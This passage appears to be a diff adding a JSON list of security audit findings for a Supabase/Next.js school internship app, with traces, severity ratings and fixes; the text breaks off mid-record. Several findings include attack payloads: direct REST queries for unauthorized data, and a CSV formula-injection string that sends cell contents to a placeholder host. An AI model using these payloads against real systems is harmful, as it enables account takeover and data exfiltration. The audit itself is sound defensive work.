@@ -1,0 +1,915 @@
+[
+  {
+    "verdict": "needs_validation",
+    "fingerprint": "AUTH-LIFECYCLE-001",
+    "title": "Password changes and account deactivation do not revoke sessions; some RLS helpers ignore active status",
+    "description": "Self password change, admin password reset, and account deactivation update database/Auth fields but do not revoke Supabase sessions or ban the Auth user. can_view_siswa, can_view_pengajuan, is_pengajuan_member, and related storage policies do not consistently check pengguna.aktif. A deactivated guru/parent/student with a still-valid JWT may continue using direct Supabase REST/Storage after the UI rejects them.",
+    "claimed_root_cause": "Session lifecycle and RLS active-state enforcement are incomplete; deactivation flips flags instead of revoking Auth sessions, and several relationship helpers do not check aktif.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "lib/actions/profile.ts",
+        "line": 119,
+        "scope": "self password update",
+        "description": "A password change updates the Auth password without revoking other sessions."
+      },
+      {
+        "kind": "propagation",
+        "file": "lib/actions/siswa.ts",
+        "line": 427,
+        "scope": "account deactivation",
+        "description": "Deactivation changes the pengguna/siswa flags without banning or signing out the Auth user."
+      },
+      {
+        "kind": "propagation",
+        "file": "supabase/migrations/20261117090100_rls.sql",
+        "line": 47,
+        "scope": "current_guru_id and can_view_siswa",
+        "description": "The relationship helpers do not check pengguna.aktif."
+      },
+      {
+        "kind": "sink",
+        "file": "supabase/migrations/20261117090200_storage.sql",
+        "line": 41,
+        "scope": "storage policies using the same helpers",
+        "description": "Signed/storage reads rely on the non-active-aware predicates."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "lib/actions/account.ts",
+        "line": 56,
+        "description": "Admin password reset updates Auth but does not revoke sessions."
+      },
+      {
+        "file": "lib/actions/guru.ts",
+        "line": 361,
+        "description": "Deactivation only updates the aktif flag."
+      },
+      {
+        "file": "supabase/migrations/20261117090100_rls.sql",
+        "line": 57,
+        "description": "can_view_siswa grants access through relationships without an active-user predicate."
+      }
+    ],
+    "blockers": [
+      "Whether Supabase Auth revokes existing refresh/access tokens after an admin password update is an external provider behavior.",
+      "Whether a deactivated user can still refresh/use a JWT against the deployed PostgREST/Storage endpoints is not observable from source alone."
+    ],
+    "validation_plan": {
+      "local": "Use a disposable Supabase project with a dummy deactivated guru: retain a session, deactivate the profile, then attempt a direct REST query for an assigned student's journal and observe the result.",
+      "deployment": "Owner confirms Supabase Auth session-revocation settings and tests a dummy deactivated account; if sessions survive, add explicit revoke/ban calls and active checks in RLS/storage policies."
+    }
+  },
+  {
+    "verdict": "needs_validation",
+    "fingerprint": "AUTH-LOGIN-RATE-001",
+    "title": "No application-level login throttle; failed password grants are bounded only by external Supabase/WAF settings",
+    "description": "The public login page renders LoginForm, whose submit handler calls the login Server Action with an identifier and password. loginAction resolves a username to an email when needed, calls supabase.auth.signInWithPassword, and on failure returns the same generic error immediately. The action, its Zod schema, and proxy.ts contain no per-account or per-IP attempt counter, progressive delay, lockout, or CAPTCHA. The only source-visible bound on repeated password grants is therefore outside the repository: Supabase Auth project rate limits, CAPTCHA, and failed-login settings, plus any hosting/WAF rules. The browser client is also built with the public anon key, so an attacker can send password grants directly to Supabase Auth without using loginAction. If the external limits are disabled or permissive, an attacker who knows a username or email can make repeated online password guesses with no application-level delay or lockout, and a weak password can be guessed.",
+    "claimed_root_cause": "Password-grant throttling is delegated entirely to external Supabase Auth and hosting/WAF controls: loginAction performs signInWithPassword and returns a generic failure without any application-level attempt counter, per-account/IP delay, lockout, or CAPTCHA, and the public anon client permits direct password grants outside the Server Action.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "components/auth/LoginForm.tsx",
+        "line": 40,
+        "scope": "login submit handler",
+        "description": "The anonymous login form calls loginAction with the submitted identifier and password."
+      },
+      {
+        "kind": "propagation",
+        "file": "lib/actions/auth.ts",
+        "line": 41,
+        "scope": "signInWithPassword password grant",
+        "description": "loginAction sends the password to Supabase Auth via signInWithPassword; no attempt counter, delay, or challenge is applied before the grant."
+      },
+      {
+        "kind": "sink",
+        "file": "lib/actions/auth.ts",
+        "line": 47,
+        "scope": "uniform failed-login return",
+        "description": "When the grant fails, the action returns the generic LOGIN_ERROR immediately; no failed-attempt record, backoff, or lockout is written, so the application does not bound the next attempt."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "lib/actions/auth.ts",
+        "line": 14,
+        "description": "loginAction is exported as a public Server Action and proceeds directly from schema parsing to the password grant; the function has no attempt counter, delay, lockout, or CAPTCHA."
+      },
+      {
+        "file": "lib/actions/auth.ts",
+        "line": 46,
+        "description": "The failure branch returns the same message for an unknown identifier and a wrong password, so it avoids enumeration but applies no throttle."
+      },
+      {
+        "file": "lib/validators/auth.ts",
+        "line": 3,
+        "description": "The login schema validates only identifier/password shape and length; it carries no attempt, IP, or challenge state."
+      },
+      {
+        "file": "proxy.ts",
+        "line": 28,
+        "description": "The proxy refreshes the Supabase session and sets the CSRF cookie; it does not count, delay, or block login requests."
+      },
+      {
+        "file": "lib/supabase/client.ts",
+        "line": 11,
+        "description": "The browser client uses the public Supabase URL/anon key, so a caller can issue password grants directly to Supabase Auth without loginAction."
+      },
+      {
+        "file": "app/(auth)/login/page.tsx",
+        "line": 113,
+        "description": "The login page renders LoginForm for anonymous visitors."
+      }
+    ],
+    "blockers": [
+      "Supabase Auth project-level sign-in rate limits, CAPTCHA, and failed-login lockout settings are external to the repository and determine whether repeated password grants are blocked before the application processes them.",
+      "Any Vercel Firewall/WAF or reverse-proxy rate rule covering the public /login page and the login Server Action is deployment configuration and is not represented in source."
+    ],
+    "validation_plan": {
+      "deployment": "Owner reads the production Supabase Auth rate-limit/abuse settings (sign-in/token endpoint limit, CAPTCHA, failed-login lockout) and the hosting/WAF rule covering /login and the login Server Action, and records each numeric limit and toggle. To confirm the provider's effective sign-in behavior without touching production, repeat the check in a disposable Supabase project with one dummy active account: make 5 consecutive wrong-password sign-ins from one client within 60 seconds and record the status and Retry-After of each; stop at the first block. If the configured sign-in limit is disabled or permissive and no WAF rule bounds the action, the app-level absence is the effective bound."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "AUTH-RESET-001",
+    "title": "Public password reset proves identity only by username and email and returns the new password",
+    "description": "The public /login forgot-password panel invokes an unauthenticated Server Action that resets the password of any active account whose username/email pair is supplied. It does not send or verify an email token, magic link, OTP, or admin approval, and it returns the generated plaintext password to the caller. The same action accepts an email as the identifier, so knowing the account email alone is sufficient. The action is available to anonymous visitors and accepts admin accounts as well as student, teacher, mentor, and parent accounts.",
+    "root_cause": "resetPasswordFromLoginAction treats a matching username/email string pair as proof of account ownership, then calls the service-role Supabase Admin API to overwrite the Auth password and returns the generated password in the action result.",
+    "intended_behavior": "A password reset must prove control of the account mailbox or an authenticated admin session before changing the credential, must never return a credential in an unauthenticated response, and should notify and invalidate active sessions for the account.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "app/(auth)/login/page.tsx",
+        "line": 115,
+        "scope": "ForgotPasswordForm on the public login page",
+        "description": "The public login page renders the forgot-password form for anonymous visitors."
+      },
+      {
+        "kind": "propagation",
+        "file": "components/auth/ForgotPasswordForm.tsx",
+        "line": 35,
+        "scope": "submit handler calls resetPasswordFromLoginAction({ identifier, email })",
+        "description": "The form sends the supplied username/email pair to the public Server Action without any prior authentication or email challenge."
+      },
+      {
+        "kind": "propagation",
+        "file": "lib/actions/password-reset.ts",
+        "line": 44,
+        "scope": "account lookup by username or email",
+        "description": "The action uses the service-role client to find an active pengguna row by username or email."
+      },
+      {
+        "kind": "propagation",
+        "file": "lib/actions/password-reset.ts",
+        "line": 95,
+        "scope": "admin.auth.admin.updateUserById",
+        "description": "The account password is overwritten after only a string comparison of the supplied email."
+      },
+      {
+        "kind": "sink",
+        "file": "lib/actions/password-reset.ts",
+        "line": 119,
+        "scope": "PasswordResetResult return value",
+        "description": "The generated password is returned to the unauthenticated caller and rendered in the form."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "lib/actions/password-reset.ts",
+        "line": 28,
+        "description": "The action is exported as a public Server Action and has no session or role guard."
+      },
+      {
+        "file": "lib/actions/password-reset.ts",
+        "line": 59,
+        "description": "The only ownership check is account.email.toLowerCase() === email."
+      },
+      {
+        "file": "lib/actions/password-reset.ts",
+        "line": 41,
+        "description": "The action uses the service-role Supabase client, so it bypasses RLS for the account lookup and password update."
+      },
+      {
+        "file": "lib/actions/password-reset.ts",
+        "line": 71,
+        "description": "The reset limiter counts only prior successful reset_sandi_mandiri audit rows; failed email guesses are not counted."
+      },
+      {
+        "file": "components/auth/ForgotPasswordForm.tsx",
+        "line": 45,
+        "description": "The returned password is placed into component state and displayed to the requester."
+      },
+      {
+        "file": "scripts/import-guru-pegawai.mjs",
+        "line": 282,
+        "description": "Imported teacher accounts use a deterministic email form, making the username/email pair derivable when this import was used."
+      },
+      {
+        "file": "scripts/import-siswa-ortu.mjs",
+        "line": 230,
+        "description": "Imported student and parent account identifiers follow deterministic username/email conventions."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authentication_level",
+        "description": "The attacker needs no authentication; the public login page exposes the form and Server Action."
+      },
+      {
+        "kind": "data_state",
+        "description": "The attacker must know or guess the target's username and the email stored on that same account. Imported accounts make these values deterministic if the import scripts were used."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The target account must be active; the public action rejects inactive accounts."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An anonymous visitor using the forgot-password panel on /login, or directly invoking the same Server Action.",
+      "payloads": [
+        "{\"identifier\":\"<dummy-username>\",\"email\":\"<dummy-email-on-same-account>\"}"
+      ],
+      "instructions": [
+        "Use a disposable Supabase project and a dummy active account created for this test; do not use a production identity.",
+        "Open /login, choose the forgot-password action, and submit the dummy username and the email stored on that dummy account.",
+        "Observe the action response and whether the new password is returned and displayed; do not use a live admin or student account."
+      ],
+      "observed_result": "Source trace shows the action reaches admin.auth.admin.updateUserById with a generated password and returns { ok: true, password } without an email proof. No live account was used in this run."
+    },
+    "remediation": {
+      "strategy": "Replace the direct reset with a Supabase resetPasswordForEmail flow that sends a single-use link or OTP to the account mailbox; never return the new password in an unauthenticated response. Keep manual resets admin-only with reauthentication and audit actor metadata. Revoke existing sessions after a reset.",
+      "code_changes": [
+        {
+          "file_name": "lib/actions/password-reset.ts",
+          "fixed_code": "Remove the public admin updateUserById path. Call supabase.auth.resetPasswordForEmail(email, { redirectTo }) for the login recovery flow; require an authenticated admin action for manual reset. Return only a generic acknowledgement, never a password."
+        },
+        {
+          "file_name": "components/auth/ForgotPasswordForm.tsx",
+          "fixed_code": "Display a generic 'check your email' acknowledgement. Do not store or render a password returned by the server."
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "high",
+        "reason": "No authentication is required; the public form is directly reachable, and imported accounts have deterministic username/email conventions. Success depends only on knowing the pair."
+      },
+      "impact": {
+        "score": "critical",
+        "reason": "Successful exploitation changes the victim's password, returns it to the attacker, and can take over any role including admin."
+      },
+      "overall_severity": "critical"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "The complete public entrypoint, lookup, email comparison, password update, and password return are visible in current source; no counter-control exists on the action path."
+    }
+  },
+  {
+    "verdict": "needs_validation",
+    "fingerprint": "AUTH-SESSION-001",
+    "title": "Auth cookies are JS-readable and lack an explicit Secure flag; no HSTS/CSP in app headers",
+    "description": "The app passes no cookieOptions to @supabase/ssr; the installed version defaults to HttpOnly:false and does not set Secure, while next.config.ts adds nosniff/XFO/Referrer-Policy but no HSTS or CSP. HttpOnly:false is likely required by the browser Supabase client used for uploads, but any XSS can read the session token; missing Secure/HSTS matters if the app is reachable over HTTP or a network attacker can strip the first request.",
+    "claimed_root_cause": "Session cookie attributes and transport/header protections are left to library defaults and deployment rather than explicit configuration.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "proxy.ts",
+        "line": 40,
+        "scope": "Supabase SSR cookie handlers",
+        "description": "The proxy passes only getAll/setAll and no cookieOptions override."
+      },
+      {
+        "kind": "propagation",
+        "file": "lib/supabase/server.ts",
+        "line": 11,
+        "scope": "server Supabase client cookie handling",
+        "description": "The server client likewise passes no cookie security options."
+      },
+      {
+        "kind": "sink",
+        "file": "node_modules/@supabase/ssr/dist/module/utils/constants.js",
+        "line": 1,
+        "scope": "default cookie options",
+        "description": "The installed defaults set httpOnly:false and no Secure flag."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "next.config.ts",
+        "line": 21,
+        "description": "Security headers include nosniff/XFO/Referrer-Policy but no HSTS or CSP."
+      },
+      {
+        "file": "proxy.ts",
+        "line": 13,
+        "description": "Only the non-sensitive pkl_csrf cookie is marked Secure in production; Supabase session cookies receive no such override."
+      }
+    ],
+    "blockers": [
+      "The actual Set-Cookie headers and HSTS/CSP headers depend on the deployed environment and any CDN/proxy.",
+      "Whether the session cookie must remain JS-readable depends on the browser upload architecture."
+    ],
+    "validation_plan": {
+      "deployment": "Inspect the production HTTPS response Set-Cookie attributes and headers, confirm HTTP-to-HTTPS redirect/HSTS, and review whether browser uploads can move to a server-signed upload path so the session cookie can be HttpOnly."
+    }
+  },
+  {
+    "verdict": "needs_validation",
+    "fingerprint": "AUTH-SIGNUP-001",
+    "title": "Public Supabase signup could create active student profiles; demo admin credentials may exist in production",
+    "description": "handle_new_user creates an active pengguna with default role siswa for any new auth.users row, with no invitation/allowlist check. There is no signup UI, but Supabase public signup is an external setting. The repo also tracks demo admin credentials and a seed script that resets demo passwords, so a deployed demo account would be directly usable and would be a prime target for the public reset finding.",
+    "claimed_root_cause": "Account provisioning trusts the Auth signup event without an invitation gate, while demo credentials/seed tooling are shipped without a production guard.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "supabase/migrations/20261117090000_init_schema.sql",
+        "line": 857,
+        "scope": "handle_new_user trigger",
+        "description": "A new auth.users row creates a pengguna profile."
+      },
+      {
+        "kind": "propagation",
+        "file": "supabase/migrations/20261117090000_init_schema.sql",
+        "line": 877,
+        "scope": "default role and active state",
+        "description": "The trigger defaults the role to siswa and active to true."
+      },
+      {
+        "kind": "sink",
+        "file": "scripts/seed-demo.mjs",
+        "line": 75,
+        "scope": "demo account credentials",
+        "description": "The seed script hardcodes a demo admin password and can reset demo passwords."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "README.md",
+        "line": 119,
+        "description": "Demo credentials, including an admin account, are documented."
+      },
+      {
+        "file": "package.json",
+        "line": 10,
+        "description": "seed:demo is exposed without a production guard."
+      },
+      {
+        "file": "lib/actions/auth.ts",
+        "line": 60,
+        "description": "The app rejects an inactive profile after login, but a public Auth signup would create an active profile via the trigger."
+      }
+    ],
+    "blockers": [
+      "Supabase Auth public-signup/email-confirmation settings are external to the repository.",
+      "Whether the production database contains demo accounts is not visible in source."
+    ],
+    "validation_plan": {
+      "deployment": "Owner checks Supabase Auth signup/confirmation settings and inspects the live pengguna/auth user list for demo accounts; disable public signup and rotate/remove any demo credentials in production."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "AUTHZ-ENROLL-001",
+    "title": "Any student can force-enroll an unassigned student into a draft and block their own application",
+    "description": "A student who owns a draft PKL application can add any active student by NIS without that student's consent, notification, or a group-size limit. The service-role lookup accepts any student, and the only business check is that the target has no other active application. Because the attacker's draft counts as an active application, the victim's own createPengajuanAction is blocked, and the victim cannot remove themselves because membership deletion is owner-only. The attacker also chooses the guru pembimbing, exposing the victim's record to a teacher of the attacker's choosing once the draft is reviewed.",
+    "root_cause": "addAnggotaAction authorizes the caller as the draft owner but does not require target consent, notify the target, cap membership, or provide a victim/admin removal path; the one-active-application trigger then turns the attacker-controlled draft into a denial-of-service lock.",
+    "intended_behavior": "Adding a student to a group must require that student's acceptance or an admin action, notify the target, and allow the target to leave a draft. Group size must be bounded and the selected supervisor must be legitimate.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "lib/actions/pengajuan.ts",
+        "line": 591,
+        "scope": "addAnggotaAction",
+        "description": "An authenticated student submits a target NIS to a draft they own."
+      },
+      {
+        "kind": "propagation",
+        "file": "lib/actions/pengajuan.ts",
+        "line": 627,
+        "scope": "service-role student lookup by NIS",
+        "description": "The action finds any active student by NIS without an invitation or relationship to the caller."
+      },
+      {
+        "kind": "propagation",
+        "file": "lib/actions/pengajuan.ts",
+        "line": 673,
+        "scope": "candidate active-application check",
+        "description": "The only target-side condition is that the student has no other active application."
+      },
+      {
+        "kind": "sink",
+        "file": "lib/actions/pengajuan.ts",
+        "line": 715,
+        "scope": "pengajuan_anggota insert",
+        "description": "The target is inserted as a member of the attacker's draft."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "lib/actions/pengajuan.ts",
+        "line": 614,
+        "description": "The target application is loaded and checked only for draft ownership and status."
+      },
+      {
+        "file": "supabase/migrations/20261117090100_rls.sql",
+        "line": 555,
+        "description": "The membership insert policy permits the draft owner to insert an arbitrary siswa_id; the delete policy is also owner-only."
+      },
+      {
+        "file": "supabase/migrations/20261117090000_init_schema.sql",
+        "line": 913,
+        "description": "enforce_one_active_pengajuan treats the attacker's draft as an active application for the target."
+      },
+      {
+        "file": "supabase/migrations/20261117090100_rls.sql",
+        "line": 57,
+        "description": "Once assigned, the chosen guru can read the victim's student-level data through can_view_siswa."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authorization_role",
+        "description": "The attacker is an authenticated student who owns a draft application."
+      },
+      {
+        "kind": "data_state",
+        "description": "The attacker knows an unassigned target student's NIS; NIS values are commonly known within a class."
+      },
+      {
+        "kind": "user_interaction",
+        "description": "The victim does not need to interact; the draft is inserted immediately and counts as active."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An authenticated student using the normal draft/group UI.",
+      "payloads": [
+        "NIS of a dummy unassigned student in a disposable project"
+      ],
+      "instructions": [
+        "In a disposable Supabase project with two dummy students and one dummy guru, create a draft as student A.",
+        "Use the add-member action to add student B's NIS, then attempt to create a separate draft as student B and attempt to remove B from A's draft.",
+        "Observe that B is locked into A's draft and cannot leave; do not use real student records."
+      ],
+      "observed_result": "Source trace shows the owner-only insert is allowed with no target consent and no target-side delete, while the one-active-application trigger blocks a competing draft. No live data was used."
+    },
+    "remediation": {
+      "strategy": "Require an invitation/acceptance flow or admin action before inserting a member, notify the target, and allow the target to leave a draft. Add a group-size cap and an admin removal/cancel path; enforce the same rule in RLS, not just the action.",
+      "code_changes": [
+        {
+          "file_name": "lib/actions/pengajuan.ts",
+          "fixed_code": "Create a pending invitation record for the target; insert into pengajuan_anggota only after the target accepts or an admin approves. Add a target-accessible leave action and reject additions beyond the configured group size."
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "high",
+        "reason": "Any student can do it with a classmate's NIS; the UI already exposes the group-add action."
+      },
+      "impact": {
+        "score": "high",
+        "reason": "The victim is locked out of their own application and their profile/journals can be exposed to a supervisor chosen by the attacker."
+      },
+      "overall_severity": "high"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "The action, one-active trigger, and owner-only membership policies form a complete source path; no consent or removal control exists."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "AUTHZ-MASTER-001",
+    "title": "Any authenticated user can enumerate broad teacher, instructor, and company master data",
+    "description": "guru_select, instruktur_select, and perusahaan_select use true for all authenticated users, and the broad table grant is not narrowed with column grants. A student can query Supabase REST directly and read every teacher's NIP/NUPTK, every instructor's phone and assignments, and every company's email/phone. The pengguna table is column-restricted, but these related master tables are not.",
+    "root_cause": "Master-data policies use an unrestricted authenticated select and column-level grants were not narrowed for related profile/company fields.",
+    "intended_behavior": "Authenticated roles should see only the master fields and relationships needed for their task; NIP/NUPTK and contact data should be relationship- or role-scoped.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "lib/supabase/client.ts",
+        "line": 8,
+        "scope": "public anon client with authenticated session",
+        "description": "Any authenticated user can call Supabase REST directly."
+      },
+      {
+        "kind": "propagation",
+        "file": "supabase/migrations/20261117090100_rls.sql",
+        "line": 465,
+        "scope": "perusahaan/guru/instruktur select policies",
+        "description": "The policies allow select to every authenticated user with using(true)."
+      },
+      {
+        "kind": "sink",
+        "file": "supabase/migrations/20261117090000_init_schema.sql",
+        "line": 144,
+        "scope": "guru, instruktur, and perusahaan columns",
+        "description": "The exposed tables include NIP/NUPTK and contact/assignment fields."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "supabase/migrations/20261117090100_rls.sql",
+        "line": 481,
+        "description": "guru_select and instruktur_select use using(true)."
+      },
+      {
+        "file": "supabase/migrations/20261117090100_rls.sql",
+        "line": 370,
+        "description": "Authenticated receives broad table privileges; no column grant narrows guru/instruktur/perusahaan."
+      },
+      {
+        "file": "supabase/migrations/20261117090000_init_schema.sql",
+        "line": 147,
+        "description": "guru exposes NIP/NUPTK; instruktur and perusahaan expose phone/email fields."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authentication_level",
+        "description": "The attacker has any valid authenticated session, including a student account."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An authenticated student using the browser Supabase client.",
+      "payloads": [
+        "GET /rest/v1/guru?select=nip,nuptk",
+        "GET /rest/v1/instruktur?select=telepon,jabatan",
+        "GET /rest/v1/perusahaan?select=email,telepon"
+      ],
+      "instructions": [
+        "In a disposable project, sign in as a dummy student and issue the REST selects with the student's JWT.",
+        "Observe whether rows for unrelated teachers, instructors, and companies are returned.",
+        "Do not query production personal data."
+      ],
+      "observed_result": "Source trace shows unrestricted authenticated select policies and no narrowing column grants for the three master tables. No live SELECT was sent."
+    },
+    "remediation": {
+      "strategy": "Replace using(true) with relationship-aware policies or expose a narrow public directory view. Revoke unnecessary columns (NIP/NUPTK/phone/email) from authenticated and grant only the fields needed by the UI.",
+      "code_changes": [
+        {
+          "file_name": "supabase/migrations/20261117090100_rls.sql",
+          "fixed_code": "Revoke all on guru/instruktur/perusahaan from authenticated, then grant select only on safe columns; add relationship-scoped policies for private contact fields."
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "high",
+        "reason": "Any authenticated student can issue the REST query with the shipped public client."
+      },
+      "impact": {
+        "score": "low",
+        "reason": "The data is school/company directory PII, not credentials or cross-tenant secrets."
+      },
+      "overall_severity": "low"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "The policies, grants, and table columns are explicit; the pengguna column restriction shows the intended pattern."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "AUTHZ-PLACEMENT-001",
+    "title": "Student-level RLS gives former or other supervisors access to journals and verification from a different placement",
+    "description": "can_view_siswa grants a guru/instruktur access to all of a student's data when any application for that student is assigned to them. jurnal_select, mutabaah_harian_select, verifikasi_jurnal, penilaian, sertifikat, tugas_siswa, and storage reads use that student-level predicate. can_verify_jurnal also checks only an application that contains the student, not the journal's own pengajuan_id. A former or other supervisor can therefore read/export current-placement journals and profile data and may insert a verification for a journal from another placement via direct Supabase REST. The guru CSV export route also selects all journals by siswa_id without an application filter, so the cross-placement read is reachable through the normal application as well as direct Supabase REST; only the two verification Server Actions re-check the journal's application.",
+    "root_cause": "Authorization helpers key access by siswa_id alone instead of the specific pengajuan_id relationship; verification policy does not bind the journal to the assigned application.",
+    "intended_behavior": "A guru/instruktur may read or verify only journals and records belonging to an active application they supervise, and only for the matching student and application.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "lib/supabase/client.ts",
+        "line": 8,
+        "scope": "browser Supabase client with public anon key and user session",
+        "description": "A lower-trust user can call Supabase REST directly without the Next.js UI."
+      },
+      {
+        "kind": "propagation",
+        "file": "supabase/migrations/20261117090100_rls.sql",
+        "line": 57,
+        "scope": "can_view_siswa",
+        "description": "The helper grants access if any application containing the student assigns the caller."
+      },
+      {
+        "kind": "propagation",
+        "file": "supabase/migrations/20261117090100_rls.sql",
+        "line": 165,
+        "scope": "can_verify_jurnal",
+        "description": "The verification helper joins by student but does not require p.id = j.pengajuan_id."
+      },
+      {
+        "kind": "sink",
+        "file": "supabase/migrations/20261117090100_rls.sql",
+        "line": 595,
+        "scope": "jurnal_select and verifikasi_insert policies",
+        "description": "Reads and verification writes are permitted by the student-level condition."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "supabase/migrations/20261117090100_rls.sql",
+        "line": 73,
+        "description": "can_view_siswa grants access through any pengajuan_anggota row for the student, regardless of application status or current placement."
+      },
+      {
+        "file": "supabase/migrations/20261117090100_rls.sql",
+        "line": 181,
+        "description": "can_verify_jurnal checks the caller's assignment through the student's memberships, not the journal's pengajuan_id."
+      },
+      {
+        "file": "lib/actions/verifikasi.ts",
+        "line": 72,
+        "description": "The normal guru action explicitly checks journal.pengajuan_id's guru_pembimbing_id, proving the intended application-level invariant."
+      },
+      {
+        "file": "app/api/guru/jurnal/[id]/export/route.ts",
+        "line": 44,
+        "description": "The export selects all journals by siswa_id with no application filter; RLS is the only gate."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authorization_role",
+        "description": "The caller is an authenticated guru or instruktur with a valid session."
+      },
+      {
+        "kind": "data_state",
+        "description": "The caller was assigned to the student in any application; the student has a journal or record from another placement."
+      },
+      {
+        "kind": "network_routing",
+        "description": "The caller uses the normal guru CSV export route or direct Supabase REST; the verification Server Actions re-check the application, but the export route does not."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "A former or other guru/instruktur using the public anon key and their own JWT directly against Supabase REST.",
+      "payloads": [
+        "GET /api/guru/jurnal/<dummy-student-id>/export",
+        "GET /rest/v1/jurnal?select=*&siswa_id=eq.<dummy-student-id>",
+        "POST /rest/v1/verifikasi_jurnal with a journal from another placement"
+      ],
+      "instructions": [
+        "In a disposable project, create a dummy student with two applications and journals under different pengajuan_id values, and assign the caller as guru to only one application.",
+        "Call GET /api/guru/jurnal/<dummy-student-id>/export with the caller's session and inspect whether journals from the unassigned application are included.",
+        "Then query jurnal and verifikasi_jurnal for the student using the caller's JWT and attempt a verification insert for the unassigned placement's journal.",
+        "Observe whether the student-level predicate returns or accepts the other placement's rows; do not use real student data."
+      ],
+      "observed_result": "Source trace shows the student-level helper and journal policy lack the application binding that the UI action enforces. No live data was used."
+    },
+    "remediation": {
+      "strategy": "Scope every student-data policy by both siswa_id and the active pengajuan_id, or expose a security-definer view/RPC that enforces the pair. Change can_verify_jurnal to require p.id = j.pengajuan_id and an active assignment. Add RLS regression tests for former supervisors and multiple placements.",
+      "code_changes": [
+        {
+          "file_name": "supabase/migrations/20261117090100_rls.sql",
+          "fixed_code": "Add pa.pengajuan_id = j.pengajuan_id to can_verify_jurnal and introduce can_view_jurnal_pengajuan(jurnal_id) that checks the journal's application relationship; add an application predicate to jurnal_select and the other student-level read policies."
+        },
+        {
+          "file_name": "app/api/guru/jurnal/[id]/export/route.ts",
+          "fixed_code": "Resolve the caller's active application for the student and filter journals by that pengajuan_id (or reject when no active assignment exists) instead of selecting every journal for siswa_id."
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "medium",
+        "reason": "Requires a former/other supervisor account and a student with records from another placement; the direct REST path is available to any authenticated user."
+      },
+      "impact": {
+        "score": "high",
+        "reason": "Cross-placement PII/photos can be read and a former supervisor may forge or block verification."
+      },
+      "overall_severity": "high"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "The helper and policy path is explicit; the normal UI re-check demonstrates the missing invariant without relying on deployment assumptions."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "INJECT-CSV-001",
+    "title": "Student journal text can inject spreadsheet formulas into the guru CSV export",
+    "description": "A student controls journal kegiatan/deskripsi fields. The guru journal CSV export quotes cells but does not neutralize leading =, +, -, or @, so a field such as =HYPERLINK(...) is interpreted as a formula when a teacher opens the CSV in Excel or Google Sheets. The admin laporan export already implements a formula-prefix guard, showing the intended control.",
+    "root_cause": "The guru export's csvCell only doubles quotes and lacks the spreadsheet-formula prefix guard used by the admin export.",
+    "intended_behavior": "Every CSV cell derived from untrusted text must be prefixed or escaped when it begins with a formula control character.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "app/(app)/guru/siswa/[id]/page.tsx",
+        "line": 278,
+        "scope": "guru journal CSV download link",
+        "description": "A guru can export the student's journals."
+      },
+      {
+        "kind": "propagation",
+        "file": "app/api/guru/jurnal/[id]/export/route.ts",
+        "line": 44,
+        "scope": "student journal query",
+        "description": "The export selects student-controlled kegiatan and deskripsi."
+      },
+      {
+        "kind": "sink",
+        "file": "app/api/guru/jurnal/[id]/export/route.ts",
+        "line": 4,
+        "scope": "csvCell",
+        "description": "The cell is quoted without a formula prefix guard."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "lib/validators/jurnal.ts",
+        "line": 18,
+        "description": "Journal text is only trimmed and length-limited; leading = + - @ is accepted."
+      },
+      {
+        "file": "app/api/admin/laporan/export/route.ts",
+        "line": 7,
+        "description": "The admin export already prefixes formula-leading cells, confirming the expected control."
+      },
+      {
+        "file": "app/api/guru/jurnal/[id]/export/route.ts",
+        "line": 56,
+        "description": "The student fields are written directly into the CSV rows."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "user_interaction",
+        "description": "A guru downloads and opens the CSV in a spreadsheet application."
+      },
+      {
+        "kind": "data_state",
+        "description": "A student journal field begins with =, +, -, or @."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An authenticated student writing a journal that a guru later exports.",
+      "payloads": [
+        "=HYPERLINK(\"https://example.invalid/?d=\"&A1,\"x\")"
+      ],
+      "instructions": [
+        "In a disposable project, create a dummy student journal whose kegiatan starts with a formula payload.",
+        "Use a dummy guru account to download /api/guru/jurnal/<dummy-student-id>/export.",
+        "Open the CSV in a spreadsheet in an isolated environment and observe formula interpretation; do not use real data."
+      ],
+      "observed_result": "Source trace shows unescaped student text reaches the CSV cell function; the admin export's guard demonstrates the missing control. No live spreadsheet was opened."
+    },
+    "remediation": {
